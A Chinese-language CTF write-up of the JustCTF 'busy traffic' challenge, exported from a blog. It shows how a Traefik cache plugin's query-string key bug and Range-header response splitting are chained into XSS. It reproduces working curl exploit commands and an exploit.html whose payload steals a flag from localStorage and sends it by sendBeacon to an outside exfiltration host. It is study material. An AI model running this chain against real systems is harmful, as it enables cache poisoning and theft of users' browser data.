@@ -1,0 +1,115 @@
+{
+  "title": "JustCTF_busy traffic__缓存投毒和请求拆分",
+  "date": "2025-08-05T12:25:57+08:00",
+  "lastmod": "2025-08-08T19:48:38+08:00",
+  "draft": false,
+  "url": "/2025/08/05/justctf_busy-traffic__缓存投毒和请求拆分/",
+  "wordpress_id": 592,
+  "wordpress_source": "https://sun1028.top/2025/08/05/justctf_busy-traffic__%e7%bc%93%e5%ad%98%e6%8a%95%e6%af%92%e5%92%8c%e8%af%b7%e6%b1%82%e6%8b%86%e5%88%86/",
+  "description": "赛后拿wp来学习分析 主要是一个请求处理的差异 const { FLAG, SECRET } = proces […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">赛后拿wp来学习分析</p>
+<p class="wp-block-paragraph">主要是一个请求处理的差异</p>
+<pre class="wp-block-preformatted">const { FLAG, SECRET } = process.env;<br/>const PORT = 3000;<br/>const app = express();<br/>app.use(express.urlencoded({ extended: true }));<br/>​<br/>​<br/>const sleep = d =&gt; new Promise(r =&gt; setTimeout(r, d));<br/>​<br/>let browser;<br/>const visit = async (url) =&gt; {<br/>    try {<br/>        if (browser) {<br/>            await browser.close();<br/>            await sleep(2000);<br/>            console.log("Terminated ongoing job.");<br/>        }<br/>        browser = await puppeteer.launch({<br/>            browser: 'chrome',<br/>            headless: true,<br/>            args: [<br/>                "--disable-features=HttpsFirstBalancedModeAutoEnable",<br/>                "--no-sandbox"<br/>            ]<br/>        });<br/>​<br/>        const ctx = await browser.createBrowserContext();<br/>​<br/>        page = await ctx.newPage();<br/>        await page.goto(`http://traefik/flag`, { timeout: 3000, waitUntil: 'domcontentloaded' });<br/>        await page.evaluate((flag) =&gt; {<br/>            localStorage.setItem('flag', flag);<br/>        }, FLAG);<br/>        await sleep(500);<br/>        await page.close();<br/>​<br/>        page = await ctx.newPage();<br/>​<br/>        await page.goto(url, { timeout: 3000, waitUntil: 'domcontentloaded' });<br/>​<br/>        await sleep(1000 * 60 * 2);<br/>​<br/>        await browser.close();<br/>        browser = null;<br/>    } catch (err) {<br/>        console.log(err);<br/>    } finally {<br/>        console.log('close');<br/>        if (browser) await browser.close();<br/>    }<br/>};<br/>​<br/>​<br/>​<br/>app.listen(PORT, () =&gt; {<br/>    console.log(`Server running on http://localhost:${PORT}`);<br/>});</pre>
+<p class="wp-block-paragraph">config</p>
+<pre class="wp-block-preformatted">http:<br/>  routers:<br/>    bot:<br/>      rule: 'PathPrefix(`/bot`)'<br/>      service: bot<br/>    dashboard:<br/>      rule: "PathPrefix(`/dashboard`) || PathPrefix(`/api`)"<br/>      service: api@internal<br/>​<br/>  services:<br/>    bot:<br/>      loadBalancer:<br/>        servers:<br/>          - url: "http://bot:3000"<br/>​<br/>  middlewares:<br/>    cache-on-steroids:<br/>      plugin:<br/>        plugin-simplecache:<br/>          path: /tmp/<br/>          CacheQueryParams: True<br/>​<br/>    maxage:<br/>      headers:<br/>        customResponseHeaders:<br/>          Cache-Control: "max-age=20"<br/>    coop:<br/>      headers:<br/>        customResponseHeaders:<br/>          Cross-Origin-Opener-Policy: "same-origin"</pre>
+<pre class="wp-block-preformatted">log:<br/>  level: INFO<br/>​<br/>accessLog: {}<br/>​<br/>entryPoints:<br/>  web:<br/>    address: ":80"<br/>    http:<br/>      middlewares:<br/>        - maxage<br/>        - coop<br/>        - cache-on-steroids<br/>​<br/>providers:<br/>  file:<br/>    filename: /config/dynamic.yml<br/>​<br/>api:<br/>  dashboard: true<br/>​<br/>experimental:<br/>  plugins:<br/>    plugin-simplecache:<br/>      moduleName: "github.com/scrazy77/plugin-simplecache-nocache"<br/>      version: "v0.0.5"</pre>
+<p class="wp-block-paragraph">官方wp中写到</p>
+<pre class="wp-block-preformatted">Find a bug in the Simple Cache library that ignores the ? in the cache key.</pre>
+<p class="wp-block-paragraph">看到说是此简单缓存库中有对于<code>?</code>缓存键忽略的错误，我去到官方文档在<a href="https://github.com/scrazy77/plugin-simplecache-nocache/blob/main/cache.go">cache.go</a>这个文件中找到漏洞点</p>
+<pre class="wp-block-preformatted">func (m *cache) cacheKey(r *http.Request) string {<br/>    if m.cfg.CacheQueryParams {<br/>        return r.Method + r.Host + r.URL.Path + r.URL.RawQuery<br/>    }<br/>​<br/>    return r.Method + r.Host + r.URL.Path<br/>}</pre>
+<p class="wp-block-paragraph"><strong><code>r.URL.Path</code></strong>：只包含 URL 的路径部分，会忽略 <code>?</code></p>
+<p class="wp-block-paragraph"><strong><code>r.URL.RawQuery</code></strong>：只包含 URL 中 <code>?</code> 及其后面的原始查询字符串</p>
+<p class="wp-block-paragraph">有一个<code>CacheQueryParams</code> 的配置选项，如果启用则<code>?</code>之后的查询参数会被考虑在内，可以看出是<code>r.URL.Path</code>的问题，其字段会自动忽略URL中的查询字符串</p>
+<p class="wp-block-paragraph">题目可能是将此设置为<code>false</code>，在此默认配置下会只使用<code>r.URL.Path</code>也就是说<code>http://example.com/assets/dashboard</code> 和 <code>http://example.com/assets/dashboard?/malicious-script</code>)这两个URL，生成的缓存键是完全相同的 (<code>GETexample.com/assets/dashboard</code>)</p>
+<p class="wp-block-paragraph">所以我们可以利用带有问号的恶意URL来投毒正常的URL路径所对应的缓存条目</p>
+<p class="wp-block-paragraph">官方提到<code>http://traefik/assets/dashboard/ABC</code>并<code>http://traefik/assets/dasboard?/ABC</code>具有相同的缓存键，也就是说我们可以向</p>
+<p class="wp-block-paragraph">我总结下来的做法就是，利用漏洞构造缓存键，进行缓存污染，然后投毒缓存，从而加载其中的main-v1.js，然后利用加载器，分别去构造执行”小工具”（e=this, t=e.name, i=t, s=2）最后执行setTimeout(i,t,s) → 实际运行 setTimeout(window.name)，然后window.name我们是可控的，从而使得恶意js被执行，XSS就能成功</p>
+<p class="wp-block-paragraph">接下来我来一步步解释</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805001221911.png"><img alt="" class="wp-image-593" data-original="/wp-content/uploads/2025/08/image-20250805001221911.png" decoding="async" height="803" loading="lazy" sizes="auto, (max-width: 717px) 100vw, 717px" src="/wp-content/uploads/2025/08/image-20250805001221911.png" width="717"/></div></figure>
+<p class="wp-block-paragraph">他是根据这个js文件当中<code>Default-qPSf0Yui.js</code>，我自己仔细去看了用到的js文件</p>
+<p class="wp-block-paragraph">包含一个动态创建新脚本元素的代码片段，即他可以动态加载脚本，该代码片段创建了一个指向的新脚本元素<code>/dashboard/traefiklabs-hub-button-app/main-v1.js</code>，可以创建<code>&lt;script&gt;</code>标签的加载器</p>
+<p class="wp-block-paragraph">可以这么理解，之所以要利用<code>api-DHmvWmr7.js</code>和<code>Default-qPSf0Yui.js</code>这俩文件是因为一个作为投毒目标，一个作为加载器工具</p>
+<pre class="wp-block-preformatted">http://traefik/assets/api-DHmvWmr7.js使用该漏洞，通过使用任意文件（例如）替换资产来毒害缓存http://traefik/assets/Default-qPSf0Yui.js</pre>
+<p class="wp-block-paragraph">响应Range：bytes=X-Y已经被缓存，从而实现响应拆分</p>
+<p class="wp-block-paragraph">wp是根据构造工具利用链达到响应拆分的目的的</p>
+<ol class="wp-block-list">
+<li><code>e=this</code></li>
+<li><code>t.e.name</code></li>
+<li><code>i=t</code></li>
+<li><code>s=2</code></li>
+<li><code>setTimeout(i,t,s)</code></li>
+</ol>
+<p class="wp-block-paragraph">解释一下为什么要构造这些</p>
+<pre class="wp-block-preformatted">e = this<br/>在浏览器上下文中，this 指向 window<br/>这一步是为了让我们后续可以访问e.localStorage<br/>​<br/>t = e.name<br/>浏览器的 window.name 是可写可读的<br/>假如我们提前设置了一个恶意 payload<br/>&lt;iframe name="alert(1)" src="..."&gt;<br/>所以e.name实际是我们控制的JavaScript字符串<br/>​<br/>i = t<br/>准备第一个参数作为函数名字符串<br/>在 JavaScript 中，setTimeout的第一个参数可以是字符串<br/>如果是字符串，会当作 JS 代码来执行<br/>​<br/>s = 2<br/>设置 setTimeout 的第三个参数（延迟时间）</pre>
+<p class="wp-block-paragraph"><code>curl</code>每个小工具都是通过发出带有标头的请求获得的<code>Range: bytes=X-Y</code>：</p>
+<pre class="wp-block-preformatted">curl -H "Host: traefik" "http://busytraffic.web.jctf.pro:10001/dashboard/&lt;some_asset&gt;" -H "Range: bytes=X-Y"</pre>
+<h1 class="wp-block-heading">第一步</h1>
+<h2 class="wp-block-heading">构造<code>e = this</code></h2>
+<p class="wp-block-paragraph">其中在<code>Default-qPSf0Yui.js</code>找到对应的能利用到的代码</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805012101677-1024x332.png"><img alt="" class="wp-image-594" data-original="/wp-content/uploads/2025/08/image-20250805012101677-1024x332.png" decoding="async" height="332" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250805012101677-1024x332.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">curl -H "Host: traefik" "http://busytraffic.web.jctf.pro:10001/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/api-DHmvWmr7.js" -H "Range: bytes=2556-2769"</pre>
+<p class="wp-block-paragraph">利用<code>?</code>触发缓存键漏洞，会省略<code>?</code>，所以会生成缓存键<code>traefik/dashboard/assets/Default-qPSf0Yui.js/../..//assets/api-DHmvWmr7.js</code>，此payload是响应<code>Default-qPSf0Yui.js</code>中的一段字节内容，然后被存放到这个缓存键当中了</p>
+<p class="wp-block-paragraph">缓存的部分是</p>
+<pre class="wp-block-preformatted">const o=document.createElement("script");o.async=!0,o.onload=()=&gt;{this.hasHubButtonComponent=customElements.get("hub-button-app")!==void 0},o.src="traefiklabs-hub-button-app/main-v1.js",document.head.appendChild(o)</pre>
+<p class="wp-block-paragraph">然后我们就可以继续利用，去分段构造“小工具”</p>
+<pre class="wp-block-preformatted"># e=this<br/>​<br/>curl -H "Host: traefik" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=27107-27112"</pre>
+<p class="wp-block-paragraph">因为污染了api-xxx这个缓存，注入了加载器gadget，所以就包含了main-v1.js，去其中去构造出e=this</p>
+<p class="wp-block-paragraph">我也在其中找到了</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805031654645.png"><img alt="" class="wp-image-595" data-original="/wp-content/uploads/2025/08/image-20250805031654645.png" decoding="async" height="132" loading="lazy" src="/wp-content/uploads/2025/08/image-20250805031654645.png" width="244"/></div></figure>
+<p class="wp-block-paragraph">这边构造好了这个e=this，接下来就是去执行它</p>
+<pre class="wp-block-preformatted">echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/a"</pre>
+<h1 class="wp-block-heading">第二步</h1>
+<h2 class="wp-block-heading">构造<code>t = e.name</code></h2>
+<pre class="wp-block-preformatted">curl -H "Host: traefik" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-fM5flT_A.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null</pre>
+<p class="wp-block-paragraph">这一步仍然是去弄加载器，只不过换了另一个缓存键去投毒</p>
+<p class="wp-block-paragraph">接下来就是继续构造片段内容</p>
+<pre class="wp-block-preformatted"># t=e.name<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=181318-181325"</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805033525329.png"><img alt="" class="wp-image-596" data-original="/wp-content/uploads/2025/08/image-20250805033525329.png" decoding="async" height="227" loading="lazy" sizes="auto, (max-width: 795px) 100vw, 795px" src="/wp-content/uploads/2025/08/image-20250805033525329.png" width="795"/></div></figure>
+<p class="wp-block-paragraph">接下来就是去执行</p>
+<pre class="wp-block-preformatted">echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/routers"</pre>
+<h1 class="wp-block-heading">第三步</h1>
+<h2 class="wp-block-heading">构造<code>i=t</code></h2>
+<pre class="wp-block-preformatted">curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-0BHxg3Xd.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null </pre>
+<p class="wp-block-paragraph">解释和上面一样，投入加载器，也就是投了那段可用内容后，接着去构造</p>
+<pre class="wp-block-preformatted"># i=t<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=76147-76149"</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805035022397.png"><img alt="" class="wp-image-597" data-original="/wp-content/uploads/2025/08/image-20250805035022397.png" decoding="async" height="181" loading="lazy" sizes="auto, (max-width: 462px) 100vw, 462px" src="/wp-content/uploads/2025/08/image-20250805035022397.png" width="462"/></div></figure>
+<p class="wp-block-paragraph">然后去执行，即设置好我们所构造的这个</p>
+<pre class="wp-block-preformatted">echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/routers"</pre>
+<h1 class="wp-block-heading">第四步</h1>
+<h2 class="wp-block-heading">构造<code>s=2</code></h2>
+<pre class="wp-block-preformatted">curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-Cq0wFHi0.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null</pre>
+<p class="wp-block-paragraph">一样的流程</p>
+<pre class="wp-block-preformatted">curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=2082-2084"</pre>
+<p class="wp-block-paragraph">执行设置</p>
+<pre class="wp-block-preformatted">echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/tcp/routers"</pre>
+<h1 class="wp-block-heading">最后一步！</h1>
+<h2 class="wp-block-heading">构造<code>setTimeout(i,t,s)</code></h2>
+<p class="wp-block-paragraph">这次不一样了，是在<code>Index-C0I-aNet.js</code>中找到了这个字段内容</p>
+<pre class="wp-block-preformatted">curl -H "Host: $domain" --path-as-is "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/assets/Index-C0I-aNet.js" -H "Range: bytes=13217-13233"</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805035247088-1024x319.png"><img alt="" class="wp-image-598" data-original="/wp-content/uploads/2025/08/image-20250805035247088-1024x319.png" decoding="async" height="319" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250805035247088-1024x319.png" width="1024"/></div></figure>
+<p class="wp-block-paragraph">最后构造好了执行</p>
+<pre class="wp-block-preformatted">echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/"</pre>
+<h1 class="wp-block-heading">执行疑问</h1>
+<p class="wp-block-paragraph">那这时候就要问了，为什么最后执行的都是这些呢？<code>#/udp/a</code>，<code>#/udp/routers</code>……..</p>
+<p class="wp-block-paragraph">这就需要去看到每次所利用的缓存键中的js文件了，因为他们要加载的话需要依赖模块</p>
+<p class="wp-block-paragraph">比如：这个 <code>Routers-fM5flT_A.js</code> 就是 <code>/udp/routers</code> 对应的页面 JS 模块</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250805040451630.png"><img alt="" class="wp-image-599" data-original="/wp-content/uploads/2025/08/image-20250805040451630.png" decoding="async" height="148" loading="lazy" sizes="auto, (max-width: 716px) 100vw, 716px" src="/wp-content/uploads/2025/08/image-20250805040451630.png" width="716"/></div></figure>
+<p class="wp-block-paragraph">其他的都是一次类推，可以查看到的</p>
+<h1 class="wp-block-heading">放上官方的利用构造链，以便理解</h1>
+<figure class="wp-block-table"><table class="has-fixed-layout"><thead><tr><th>No</th><th>URL Fragment</th><th>Poisoned Asset</th><th>Gadget</th></tr></thead><tbody><tr><td>1.</td><td><code>#/udp/a</code></td><td><code>api-DHmvWmr7.js</code></td><td><code>e=this</code></td></tr><tr><td>2.</td><td><code>#/udp/routers</code></td><td><code>Routers-fM5flT_A.js</code></td><td><code>t=e.name</code></td></tr><tr><td>3.</td><td><code>#/http/routers</code></td><td><code>Routers-0BHxg3Xd.js</code></td><td><code>i=t</code></td></tr><tr><td>4.</td><td><code>#/tcp/routers</code></td><td><code>Routers-Cq0wFHi0.js</code></td><td><code>s=2</code></td></tr><tr><td>5.</td><td><code>#/</code></td><td><code>Index-C0I-aNet.js</code></td><td><code>setTimeout(i,t,s)</code></td></tr></tbody></table></figure>
+<p class="wp-block-paragraph">可以通过使用 <code>Host:traefik</code> 发送请求来在 <code>http://traefik</code> 上执行缓存中毒</p>
+<h1 class="wp-block-heading">总结</h1>
+<p class="wp-block-paragraph">从利用链上可以清晰的理解到这道题具体是怎么完成的</p>
+<p class="wp-block-paragraph">漏洞利用脚本</p>
+<p class="wp-block-paragraph"><a href="https://gist.github.com/terjanq/4e7b495d960f78408b045f62ed8e1b1c#file-exploit-html"><strong>exploit.html</strong></a></p>
+<pre class="wp-block-preformatted">&lt;body&gt;&lt;/body&gt;<br/>&lt;script&gt;<br/>​<br/>  const DOMAIN = 'http://traefik';<br/>  const sleep = d =&gt; new Promise(r=&gt;setTimeout(r,d));<br/>  const EXFIL = 'https://terjanq.me/exfil';<br/>  const XSS = `<br/>    var win = window.open("${DOMAIN}/%GG");<br/>    setTimeout(()=&gt;{<br/>      navigator.sendBeacon("${EXFIL}/flag", win.localStorage.getItem("flag"));<br/>    }, 1000);<br/>  `;<br/>  const URLS = [<br/>    `${DOMAIN}/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/a`,<br/>    `${DOMAIN}/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/routers`,<br/>    `${DOMAIN}/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/http/routers`,<br/>    `${DOMAIN}/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/tcp/routers`,<br/>    `${DOMAIN}/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/`<br/>​<br/>  ]<br/>  onload = async () =&gt; {<br/>    const ifr = document.createElement('iframe');<br/>    ifr.name = XSS;<br/>    document.body.appendChild(ifr);<br/>    ifr.src = URLS[0];<br/>    const win = ifr.contentWindow;<br/>​<br/>    await sleep(30_000);<br/>    win.location = URLS[1];<br/>    await sleep(30_000);<br/>    win.location = URLS[2];<br/>    await sleep(30_000);<br/>    win.location = URLS[3];<br/>    await sleep(1_000);<br/>    win.location = URLS[4];<br/>  }<br/>​<br/>&lt;/script&gt;</pre>
+<p class="wp-block-paragraph"><a href="https://gist.github.com/terjanq/4e7b495d960f78408b045f62ed8e1b1c#file-xss-v3-5-0-sh"><strong>xss-v3.5.0.sh</strong></a></p>
+<pre class="wp-block-preformatted">#!/bin/bash<br/>​<br/># localhost:3333 traefik<br/>domain="traefik"<br/>server="http://busytraffic.web.jctf.pro:11001"<br/>​<br/># Spawn a script to ./traefiklabs-hub-button-app/main-v1.js at http://localhost:3333/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/a<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/api-DHmvWmr7.js" -H "Range: bytes=2556-2769"<br/>​<br/>echo -e ""<br/>​<br/># e=this<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=27107-27112"<br/>​<br/>echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/a"<br/>sleep 28s<br/>​<br/># Spawn a script to ./traefiklabs-hub-button-app/main-v1.js at http://localhost:3333/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/routers<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-fM5flT_A.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null<br/>​<br/># t=e.name<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=181318-181325"<br/>​<br/>echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/udp/routers"<br/>sleep 28s<br/>​<br/># Spawn a script to ./traefiklabs-hub-button-app/main-v1.js at http://localhost:3333/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/http/routers<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-0BHxg3Xd.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null <br/>​<br/># i=t<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=76147-76149"<br/>​<br/>echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/http/routers"<br/>sleep 28s<br/>​<br/># Spawn a script to ./traefiklabs-hub-button-app/main-v1.js at http://localhost:3333/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/tcp/routers<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js?/../..//assets/Routers-Cq0wFHi0.js" -H "Range: bytes=2556-2769" -s &gt; /dev/null<br/>​<br/># s=2<br/>curl -H "Host: $domain" "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/traefiklabs-hub-button-app/main-v1.js" -H "Range: bytes=2082-2084"<br/>​<br/>echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/tcp/routers"<br/>sleep 1<br/>​<br/># Execute XSS at http://localhost:3333/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/<br/># setTimeout(i,t,s)<br/>curl -H "Host: $domain" --path-as-is "$server/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/assets/Index-C0I-aNet.js" -H "Range: bytes=13217-13233"<br/>​<br/>echo -e "\nvisit http://$domain/dashboard/assets/Default-qPSf0Yui.js/..%2f..%2f/#/"<br/>​<br/>echo ''</pre>
+<p class="wp-block-paragraph">总得来说，这个题出的很精妙，只不过要去拼凑和构造有些麻烦，还有就是投毒可能不成功，导致接收不到，多打几次才行</p>
+
